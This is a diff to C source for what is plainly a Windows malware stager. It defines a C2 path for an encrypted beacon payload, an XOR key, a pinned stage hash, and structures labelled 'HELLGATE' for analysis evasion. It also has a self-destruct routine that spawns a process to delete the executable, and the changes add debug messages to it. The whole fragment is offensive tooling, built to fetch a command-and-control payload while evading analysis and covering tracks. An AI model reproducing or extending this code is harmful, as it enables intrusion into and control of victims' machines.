@@ -15,7 +15,7 @@
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
-#define STAGE_SHA256 "$STAGE_SHA_HEX"
+#define STAGE_SHA256 "c58d9b0ca5894bcea32e828726836c1cef1b8b43f81dc3cb552e500aabd95900"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
@@ -54,9 +54,12 @@ typedef struct _PEB {
 void selfDestruct();
 
 void selfDestruct() {
+    printf("[*] Initiating self-destruct...\n");
+    fflush(stdout);
     
     char exePath[MAX_PATH];
     if (!GetModuleFileNameA(NULL, exePath, MAX_PATH)) {
+        printf("[-] Failed to get executable path\n");
         return;
     }
     
@@ -96,8 +99,12 @@ void selfDestruct() {
                       NULL, NULL, &si, &pi)) {
         CloseHandle(pi.hThread);
         CloseHandle(pi.hProcess);
+    } else {
+        printf("[-] Failed to spawn cleanup process\n");
     }
     
+    printf("[+] Self-destruct sequence activated. Exiting now...\n");
+    fflush(stdout);
     
     ExitProcess(0);
 }
